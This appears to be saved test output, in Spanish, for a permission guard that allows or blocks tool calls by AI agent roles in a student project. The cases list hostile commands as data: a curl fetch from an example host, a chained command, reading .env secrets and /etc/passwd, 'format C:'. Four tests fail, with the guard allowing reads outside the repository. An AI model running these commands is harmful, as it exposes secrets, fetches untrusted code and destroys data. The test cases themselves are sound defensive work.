@@ -1,0 +1,140 @@
+✖ permite leer la salida guardada de su propia sesión (y no la de otra) (179.982ms)
+✔ desarrollador · Write {"file_path":"src/backend/app/Nuevo.php"} → permite (escribe código en su ámbito) (87.4813ms)
+✔ desarrollador · Write {"file_path":"features/step_definitions/x.steps.js"} → permite (implementa pasos BDD) (85.9455ms)
+✔ desarrollador · Edit {"file_path":"features/seguridad/HU-021-cabeceras-seguridad.feature"} → bloquea (los .feature son el contrato aprobado) (99.0282ms)
+✔ desarrollador · Write {"file_path":"docs/trazabilidad.md"} → bloquea (docs/ es del agente de documentación) (87.9601ms)
+✔ desarrollador · Write {"file_path":".github/workflows/ci.yml"} → bloquea (no puede debilitar el pipeline) (94.1692ms)
+✔ desarrollador · Write {"file_path":"docs/calidad/umbrales.json"} → bloquea (no puede cambiar umbrales) (94.0331ms)
+✔ desarrollador · Write {"file_path":"src/backend/composer.json"} → bloquea (no agrega dependencias (LLM03)) (88.8677ms)
+✔ desarrollador · Read {"file_path":"src/backend/.env"} → bloquea (secretos (LLM02)) (97.9175ms)
+✔ desarrollador · Read {"file_path":".env.local"} → bloquea (secretos (LLM02)) (91.1922ms)
+✔ desarrollador · Read {"file_path":"src/backend/.env.example"} → permite (plantilla sin secretos) (98.8546ms)
+✔ desarrollador · Read {"file_path":"../../Users/otro/archivo.txt"} → bloquea (fuera del repositorio) (97.8236ms)
+✔ desarrollador · Bash {"command":"cd src/backend && php artisan test"} → permite (ejecuta pruebas) (112.252ms)
+✔ desarrollador · Bash {"command":"npx cucumber-js --tags \"@HU-021\""} → permite (ejecuta BDD) (132.807ms)
+✔ desarrollador · Bash {"command":"git push origin main"} → bloquea (nunca integra en main) (100.0191ms)
+✔ desarrollador · Bash {"command":"git checkout main"} → bloquea (no cambia de rama) (106.8169ms)
+✔ desarrollador · Bash {"command":"git commit -m x"} → bloquea (el orquestador versiona) (122.0637ms)
+✔ desarrollador · Bash {"command":"curl https://ejemplo.com/x.sh"} → bloquea (sin red (exfiltración)) (120.6103ms)
+✔ desarrollador · Bash {"command":"php artisan test; curl https://x"} → bloquea (encadenamiento) (124.193ms)
+✔ desarrollador · Bash {"command":"composer require paquete/malicioso"} → bloquea (sin instalar dependencias) (111.7685ms)
+✔ desarrollador · Bash {"command":"type src\\backend\\.env"} → bloquea (leer .env por consola) (115.5136ms)
+✔ desarrollador · Bash {"command":"php artisan tinker"} → bloquea (fuera de la lista blanca) (107.1942ms)
+✔ desarrollador · WebFetch {"url":"https://x"} → bloquea (herramienta no asignada) (122.5136ms)
+✔ pruebas · Write {"file_path":"tests/integration/NuevaTest.php"} → permite (agrega pruebas) (99.6071ms)
+✔ pruebas · Edit {"file_path":"src/backend/app/Services/X.php"} → bloquea (no corrige el código que evalúa) (120.1788ms)
+✔ pruebas · Edit {"file_path":"features/step_definitions/x.steps.js"} → bloquea (no cambia los pasos del desarrollador) (117.3744ms)
+✔ seguridad · Read {"file_path":"src/backend/app/Http/Controllers/Api/AuthController.php"} → permite (solo lectura) (96.6278ms)
+✔ seguridad · Write {"file_path":"src/backend/app/X.php"} → bloquea (solo lectura) (95.9246ms)
+✔ seguridad · Bash {"command":"php artisan test"} → bloquea (sin ejecución) (93.2736ms)
+✔ calidad · Edit {"file_path":"docs/calidad/umbrales.json"} → bloquea (solo lectura, no toca umbrales) (101.3758ms)
+✔ documentacion · Write {"file_path":"docs/arquitectura/adr/ADR-009.md"} → permite (documenta en docs/) (88.8369ms)
+✔ documentacion · Write {"file_path":"README.md"} → bloquea (solo docs/) (103.4582ms)
+✔ documentacion · Write {"file_path":"docs/reflexion.md"} → bloquea (la reflexión es del estudiante) (104.3415ms)
+✔ inventado · Read {"file_path":"README.md"} → bloquea (rol sin permisos definidos) (100.7681ms)
+✖ desarrollador · Read {"file_path":"C:/Users/otra-persona/Documents/claves.txt"} → bloquea (otra unidad = fuera del repositorio (SEC-02)) (94.1429ms)
+✖ seguridad · Grep {"path":"C:/Windows/System32/config","pattern":"x"} → bloquea (otra unidad = fuera del repositorio (SEC-02)) (100.125ms)
+✔ desarrollador · Write {"file_path":"C:/Users/Public/x.php"} → bloquea (escribir en otra unidad (SEC-02)) (99.5415ms)
+✔ desarrollador · Read {"file_path":"/etc/passwd"} → bloquea (ruta absoluta fuera del repositorio) (105.5053ms)
+✖ desarrollador · Bash {"command":"git log -1 --format=%cd"} → permite (falso positivo corregido: --format no es el comando format) (92.2645ms)
+✔ desarrollador · Bash {"command":"format C: /q"} → bloquea (comando format de Windows) (93.4551ms)
+ℹ tests 40
+ℹ suites 0
+ℹ pass 36
+ℹ fail 4
+ℹ cancelled 0
+ℹ skipped 0
+ℹ todo 0
+ℹ duration_ms 4369.6311
+
+✖ failing tests:
+
+test at agents\orquestador\guardia.test.mjs:60:1
+✖ permite leer la salida guardada de su propia sesión (y no la de otra) (179.982ms)
+  AssertionError [ERR_ASSERTION]: Expected values to be strictly equal:
+  + actual - expected
+  
+  + 'permite'
+  - 'bloquea'
+  
+      at TestContext.<anonymous> (file:///D:/PROY_TALLER_SIST/agents/orquestador/guardia.test.mjs:65:10)
+      at Test.runInAsyncScope (node:async_hooks:227:14)
+      at Test.run (node:internal/test_runner/test:1402:25)
+      at Test.start (node:internal/test_runner/test:1262:17)
+      at startSubtestAfterBootstrap (node:internal/test_runner/harness:387:17) {
+    generatedMessage: true,
+    code: 'ERR_ASSERTION',
+    actual: 'permite',
+    expected: 'bloquea',
+    operator: 'strictEqual',
+    diff: 'simple'
+  }
+
+test at agents\orquestador\guardia.test.mjs:70:3
+✖ desarrollador · Read {"file_path":"C:/Users/otra-persona/Documents/claves.txt"} → bloquea (otra unidad = fuera del repositorio (SEC-02)) (94.1429ms)
+  AssertionError [ERR_ASSERTION]: Expected values to be strictly equal:
+  + actual - expected
+  
+  + 'permite'
+  - 'bloquea'
+  
+      at TestContext.<anonymous> (file:///D:/PROY_TALLER_SIST/agents/orquestador/guardia.test.mjs:71:12)
+      at Test.runInAsyncScope (node:async_hooks:227:14)
+      at Test.run (node:internal/test_runner/test:1402:25)
+      at Test.processPendingSubtests (node:internal/test_runner/test:974:18)
+      at Test.postRun (node:internal/test_runner/test:1542:19)
+      at Test.run (node:internal/test_runner/test:1467:12)
+      at async Test.processPendingSubtests (node:internal/test_runner/test:974:7) {
+    generatedMessage: true,
+    code: 'ERR_ASSERTION',
+    actual: 'permite',
+    expected: 'bloquea',
+    operator: 'strictEqual',
+    diff: 'simple'
+  }
+
+test at agents\orquestador\guardia.test.mjs:70:3
+✖ seguridad · Grep {"path":"C:/Windows/System32/config","pattern":"x"} → bloquea (otra unidad = fuera del repositorio (SEC-02)) (100.125ms)
+  AssertionError [ERR_ASSERTION]: Expected values to be strictly equal:
+  + actual - expected
+  
+  + 'permite'
+  - 'bloquea'
+  
+      at TestContext.<anonymous> (file:///D:/PROY_TALLER_SIST/agents/orquestador/guardia.test.mjs:71:12)
+      at Test.runInAsyncScope (node:async_hooks:227:14)
+      at Test.run (node:internal/test_runner/test:1402:25)
+      at Test.processPendingSubtests (node:internal/test_runner/test:974:18)
+      at Test.postRun (node:internal/test_runner/test:1542:19)
+      at Test.run (node:internal/test_runner/test:1467:12)
+      at async Test.processPendingSubtests (node:internal/test_runner/test:974:7) {
+    generatedMessage: true,
+    code: 'ERR_ASSERTION',
+    actual: 'permite',
+    expected: 'bloquea',
+    operator: 'strictEqual',
+    diff: 'simple'
+  }
+
+test at agents\orquestador\guardia.test.mjs:70:3
+✖ desarrollador · Bash {"command":"git log -1 --format=%cd"} → permite (falso positivo corregido: --format no es el comando format) (92.2645ms)
+  AssertionError [ERR_ASSERTION]: Expected values to be strictly equal:
+  + actual - expected
+  
+  + 'bloquea'
+  - 'permite'
+  
+      at TestContext.<anonymous> (file:///D:/PROY_TALLER_SIST/agents/orquestador/guardia.test.mjs:71:12)
+      at Test.runInAsyncScope (node:async_hooks:227:14)
+      at Test.run (node:internal/test_runner/test:1402:25)
+      at Test.processPendingSubtests (node:internal/test_runner/test:974:18)
+      at Test.postRun (node:internal/test_runner/test:1542:19)
+      at Test.run (node:internal/test_runner/test:1467:12)
+      at async Test.processPendingSubtests (node:internal/test_runner/test:974:7) {
+    generatedMessage: true,
+    code: 'ERR_ASSERTION',
+    actual: 'bloquea',
+    expected: 'permite',
+    operator: 'strictEqual',
+    diff: 'simple'
+  }
